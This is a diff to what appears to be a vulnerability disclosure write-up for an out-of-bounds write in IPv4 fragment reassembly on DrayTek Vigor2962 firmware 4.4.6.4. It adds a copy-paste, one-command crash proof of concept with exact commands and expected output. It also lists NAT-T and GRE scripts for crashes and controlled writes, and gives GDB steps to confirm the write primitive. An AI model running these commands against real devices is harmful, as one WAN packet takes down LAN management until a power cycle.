@@ -64,10 +64,13 @@ Confirmed impact on physical 4.4.6.4 hardware:
 
 **Validation environment:** all dynamic validation in this case was performed on
 physical Vigor2962 hardware (Armada 3720, Linux host + MUSDK/NETA + `dray_dpdk`)
-running firmware 4.4.6.4. The project's current QEMU emulation boots the outer
+running firmware 4.4.6.4. The research workspace's current QEMU emulation
+(`emulation/linux-then-drayos`, not included in this repository) boots the outer
 Linux and DrayOS guests over VirtIO and explicitly skips MUSDK/DPDK; it does not
 start `dray_dpdk`, and neither the OOB write nor the TX-completion crash site is
 reachable there. See [Validation environment and emulation boundary](#55-validation-environment-and-emulation-boundary).
+
+A copy-paste, one-command crash PoC is provided in [§3](#3-poc).
 
 ## 2. Preconditions
 
@@ -89,12 +92,83 @@ reachable there. See [Validation environment and emulation boundary](#55-validat
   `dray_dpdk` processes are restarted by the device monitor after a crash, but
   LAN management remained offline in observed runs until power cycle.
 - Optional GDB/root access to the device's outer Linux is only needed to collect
-  the debugger/core evidence described in sections 4–5; it is not part of the
+  the debugger/core evidence described in sections 3–5; it is not part of the
   attack surface.
 
-## 3. Root Cause Analysis
+## 3. PoC
 
-### 3.1 Data path and entry points
+### 3.1 One-command crash demo (NAT-T, recommended)
+
+On the WAN-side Linux validation host, from the repository root `cd` into `poc/`
+and pass only the target WAN IPv4 address. Prerequisites: WAN1 reachable at L2, firmware 4.4.6.4 default
+configuration, and the LAN client netns `lancli` described in
+[§5.2](#52-prepare-the-lan-side-normal-forwarding-load). If the LAN client is
+external, add `--no-lan-load` and generate normal LAN→WAN forwarding load
+yourself.
+
+```bash
+cd cases/DRV2962-0001-MUSDK-ipv4-fragment-reassembly-oob/poc
+sudo python3 poc_natt_crash.py 192.168.8.105
+```
+
+That is the complete trigger. The script automatically:
+
+- discovers the WAN interface, source IPv4 and target WAN MAC from the route,
+  neighbour table and ARP (`--iface/--src-ip/--dst-mac` are optional overrides);
+- starts the normal default-config LAN→WAN forwarding load through the
+  pre-configured `lancli` netns and a UDP sink, then sends 3000 benign WAN RX
+  rotation frames;
+- sends **exactly one** NAT-T `maxctrl` OOB datagram (two fragments,
+  `T1=1580`, `T2=63995`, `L=63975`, write end `head+65763`).
+
+Expected output (trimmed from the validation run):
+
+```text
+[*] target=192.168.8.105 iface=enp5s0 src=192.168.8.102 dst_mac=14:49:bc:a3:c4:a1
+[+] entry=natt mode=maxctrl ... memcpy_len=63975 v5_wrapped=5
+[+] WAN RX ring rotation: 3000 benign UDP frames sent (payload 'Q')
+[+] Sent ONE OOB datagram mode=maxctrl ident=0xa6fb
+[+] LAN->WAN normal forwarded load received: 55861 packets / 78205400 bytes
+[+] Done. Expected on success: dray_dpdk 'Process Die' in errorDetectedTimeLog, LAN unreachable; power-cycle to recover.
+```
+
+Expected device result on physical 4.4.6.4:
+
+- LAN management becomes unreachable; WAN80 may stay reachable;
+- `/app/core/errorDetectedTimeLog` records `dpdk_dies_Process Die` and
+  `dray_dpdk` restarts with a new PID;
+- power-cycle the device to recover.
+
+Validated copy-paste run on physical 4.4.6.4: `Process Die` at
+`20261224_113608`, `dray_dpdk` PID 1462→2458, crash PC `0x7af300`. The single
+OOB datagram relies on normal in-flight TX mbufs; if a run misses, recover and
+run the same command again (no OOB loop inside the script).
+
+`--print-only` previews geometry and plan without sending.
+
+### 3.2 Other scripts
+
+Every script takes the target WAN IP as its only required argument; commands
+below are run from `poc/`. Crash demo: `poc_natt_crash.py`; the others are for
+the second entry or GDB/write-primitive verification.
+
+| Script | Entry | Purpose | Usage |
+|---|---|---|---|
+| `poc_natt_crash.py` | NAT-T | **Single-datagram crash (recommended demo)** | `sudo python3 poc_natt_crash.py <TARGET_WAN_IP>` |
+| `poc_gre_crash.py` | GRE | Same single-datagram crash, second default entry | `sudo python3 poc_gre_crash.py <TARGET_WAN_IP>` |
+| `poc_natt_precise_oob.py` | NAT-T | Controlled precise OOB write (`N=1..1462`) | `sudo python3 poc_natt_precise_oob.py <TARGET_WAN_IP> --oob-len 64` |
+| `poc_gre_precise_oob.py` | GRE | Controlled precise OOB write | `sudo python3 poc_gre_precise_oob.py <TARGET_WAN_IP> --oob-len 64` |
+| `poc_natt_max_oob.py` | NAT-T | Max-length / wrap OOB modes | `sudo python3 poc_natt_max_oob.py <TARGET_WAN_IP> --mode maxlen` |
+| `poc_gre_max_oob.py` | GRE | Max-length / wrap OOB modes | `sudo python3 poc_gre_max_oob.py <TARGET_WAN_IP> --mode maxlen` |
+
+All scripts share `musdk_fragment_oob_common.py` (frame builder, auto-discovery,
+crash harness). `--mode` accepts `maxlen` (L=65515), `maxctrl` (max write reach,
+default for crash) and `large`. `--print-only` only prints geometry/plan. Details of the
+frames and crash path are in [§4](#4-root-cause-analysis) and [§5](#5-real-device-validation-procedure).
+
+## 4. Root Cause Analysis
+
+### 4.1 Data path and entry points
 
 ```text
 WAN1 physical port
@@ -128,7 +202,7 @@ Vector sources: [`dataflow.svg`](dataflow.svg), [`topology.svg`](topology.svg).
   crash site, so they are documented as one case (one root cause, one crash
   location), not as multiple findings.
 
-### 3.2 Vulnerable length arithmetic
+### 4.2 Vulnerable length arithmetic
 
 The vulnerable `memcpy` uses four length values from different domains:
 
@@ -202,7 +276,7 @@ Bounds and constraints:
   controlled OOB payload to `head+2176`. N is limited to 1462 by the 1500-byte
   second frame.
 
-### 3.3 Crash mechanism in the TX completion loop
+### 4.3 Crash mechanism in the TX completion loop
 
 The OOB write lands inside the shared `pktmbuf` pool and overwrites adjacent
 mbuf objects. When an active TX mbuf in the copied range has its `next` pointer
@@ -240,7 +314,7 @@ grooming and then sends **one** OOB datagram. In validation this crashed
 individual run can miss, in which case the single-datagram script may be run
 again after recovery (there is no repeated OOB loop inside the script).
 
-### 3.4 GDB confirmation of the write primitive
+### 4.4 GDB confirmation of the write primitive
 
 GDB at the `memcpy` call site `0x4a31d0` confirmed the arguments and readback:
 
@@ -254,46 +328,6 @@ GDB at the `memcpy` call site `0x4a31d0` confirmed the arguments and readback:
 See `artifacts/gdb-natt-precise-oob.txt`, `artifacts/gdb-gre-precise-oob.txt`,
 and `artifacts/gdb-natt-max-hit-summary.txt`.
 
-## 4. PoC Scripts and Entry Points
-
-All scripts are in `poc/` and share `poc/musdk_fragment_oob_common.py`. The
-entry-specific files are intentionally small, one per entry and purpose.
-
-| Entry | Script | Purpose |
-|---|---|---|
-| NAT-T (default, recommended) | `poc_natt_crash.py` | **Single-script, single-OOB-datagram crash**: normal LAN→WAN forwarding load + benign WAN RX rotation, then one `maxctrl` NAT-T datagram. |
-| NAT-T | `poc_natt_precise_oob.py` | One controlled-precise NAT-T datagram, `N=1..1462`, OOB start head+2176; for write/GDB validation. |
-| NAT-T | `poc_natt_max_oob.py` | One `maxlen` / `maxctrl` / `large` uint16-wrap NAT-T datagram; for max length/write-reach validation. |
-| GRE (second default entry) | `poc_gre_crash.py` | Same single-script/single-OOB-datagram crash mechanism over IPv4 proto 47 + GRE 0x880b. |
-| GRE | `poc_gre_precise_oob.py` | Controlled-precise GRE datagram, `N=1..1462`. |
-| GRE | `poc_gre_max_oob.py` | One `maxlen` / `maxctrl` / `large` uint16-wrap GRE datagram. |
-
-Entry selection:
-
-- **NAT-T** is the preferred public/default entry: UDP/4500 is parsed by the
-  default NAT-T/IPsec pass-through path and needs no SA or peer configuration.
-- **GRE** is also a default WAN parser path (`proto 47` + GRE `0x880b`); no
-  PPTP session is required to reach the reassembly function. It is provided as
-  a separate entry script to demonstrate reachability, but it is not required
-  for the primary NAT-T reproduction.
-- Configured IPsec-policy/WireGuard entries share the same vulnerable function
-  and are not separately scripted.
-
-Script style/usage:
-
-```text
-python3 poc_natt_crash.py      <wan-iface> [--dst-ip ...] [--dst-mac ...] [options]
-python3 poc_gre_crash.py       <wan-iface> [options]
-python3 poc_natt_precise_oob.py <wan-iface> --oob-len N
-python3 poc_gre_precise_oob.py  <wan-iface> --oob-len N
-python3 poc_natt_max_oob.py    <wan-iface> --mode maxlen|maxctrl|large
-python3 poc_gre_max_oob.py     <wan-iface> --mode maxlen|maxctrl|large
-```
-
-Defaults are the validation lab values (`enp5s0`, WAN `192.168.8.105`, attacker
-WAN `192.168.8.102`, target WAN MAC `14:49:bc:a3:c4:a1`). Replace them with the
-target lab values and pass `--src-mac` if source MAC auto-detection is not
-available. All scripts support `--print-only` to print geometry without sending.
 
 ## 5. Real-Device Validation Procedure
 
@@ -334,8 +368,8 @@ Extract `dray_dpdk` from the firmware image for GDB:
 ### 5.2 Prepare the LAN-side normal forwarding load
 
 The crash script starts the normal LAN→WAN forwarding load itself using a
-netns. Example setup for a dual-homed Linux validation host (replace `enp6s0`
-with the LAN-side NIC and addresses as appropriate):
+netns. Example one-time setup for a dual-homed Linux validation host (skip if `lancli`
+already exists; replace `enp6s0` with the LAN-side NIC and addresses as appropriate):
 
 ```bash
 sudo ip netns add lancli
@@ -349,12 +383,12 @@ sudo ip netns exec lancli ping -c1 192.168.1.1
 sudo ip netns exec lancli ping -c1 192.168.8.102   # WAN-side lab host
 ```
 
-The default `poc_*_crash.py` values use `--lan-netns lancli`,
-`--lan-dst 192.168.8.102`, `--lan-port 9999`, `--lan-duration 4`,
-`--lan-threads 2`. The script binds a UDP sink on the WAN-side host and starts
-two UDP workers in the LAN netns; the LAN→WAN forwarding path of the DUT carries
-the load to the WAN-side sink. Verify that `ping 192.168.8.102` from `lancli`
-works before testing.
+The crash scripts use `--lan-netns lancli` by default; `--lan-dst` defaults to
+the auto-detected WAN-side source IPv4 (`192.168.8.102` in this lab), with
+`--lan-port 9999`, `--lan-duration 4`, `--lan-threads 2`. The script binds a UDP
+sink on the WAN-side host and starts two UDP workers in the LAN netns; the
+LAN→WAN forwarding path of the DUT carries the load to the WAN-side sink. Verify
+that `ping 192.168.8.102` from `lancli` works before testing.
 
 If an external LAN client will generate the forwarding load instead, pass
 `--no-lan-load` to the crash script and start that normal load yourself for the
@@ -363,12 +397,12 @@ datagram.
 
 ### 5.3 Verify controlled OOB write (optional, GDB)
 
-1. Check the generated geometry without sending:
+1. Check the generated geometry without sending (from the case directory):
 
 ```bash
-python3 poc/poc_natt_precise_oob.py enp5s0 --print-only --oob-len 1462
-python3 poc/poc_gre_precise_oob.py  enp5s0 --print-only --oob-len 1462
-python3 poc/poc_natt_max_oob.py     enp5s0 --print-only --mode maxctrl
+python3 poc/poc_natt_precise_oob.py <TARGET_WAN_IP> --print-only --oob-len 1462
+python3 poc/poc_gre_precise_oob.py  <TARGET_WAN_IP> --print-only --oob-len 1462
+python3 poc/poc_natt_max_oob.py     <TARGET_WAN_IP> --print-only --mode maxctrl
 ```
 
 Expected: NAT-T/GRE precise `dest=head+2172`, `OOB_start=head+2176`,
@@ -390,7 +424,7 @@ x/32bx $x0
 3. Send one precise datagram from the WAN host, for example:
 
 ```bash
-sudo python3 poc/poc_natt_precise_oob.py enp5s0 --oob-len 64 --marker NATT_OOB_START!
+sudo python3 poc/poc_natt_precise_oob.py <TARGET_WAN_IP> --oob-len 64 --marker NATT_OOB_START!
 ```
 
 Expected: `x2=68`; `dest+4` is `head+2176`; readback shows `NATT_OOB_START!` at
@@ -404,9 +438,8 @@ avoid pausing `dray_dpdk` heartbeat; do not use GDB for crash validation.
 2. Run the single-script crash PoC once:
 
 ```bash
-sudo python3 poc/poc_natt_crash.py enp5s0 \
-  --dst-ip 192.168.8.105 --dst-mac 14:49:bc:a3:c4:a1 \
-  --lan-netns lancli --lan-dst 192.168.8.102
+# from the case directory (or run `cd poc` and omit the `poc/` path prefix)
+sudo python3 poc/poc_natt_crash.py 192.168.8.105
 ```
 
 The script:
@@ -505,7 +538,9 @@ Additional 4.4.6.4 validation runs that hit the same crash site:
   `dce2c52653f803ac639868e22f1cd7c9`, `PC=0x7af300`,
   `x20/x27=0x5151...`;
 - GRE single-datagram rerun through the public script: `20261224_095614`
-  `Process Die`.
+  `Process Die`;
+- one-command demo (`poc_natt_crash.py 192.168.8.105`): `20261224_113608`
+  `Process Die`, PID 1462→2458 (record in `errorDetectedTimeLog-excerpt.txt`).
 
 Core dumps were captured with `core_pattern=/app/core/%e.core`; the monitor
 restarts `dray_dpdk` after `Process Die`. LAN did not recover automatically in
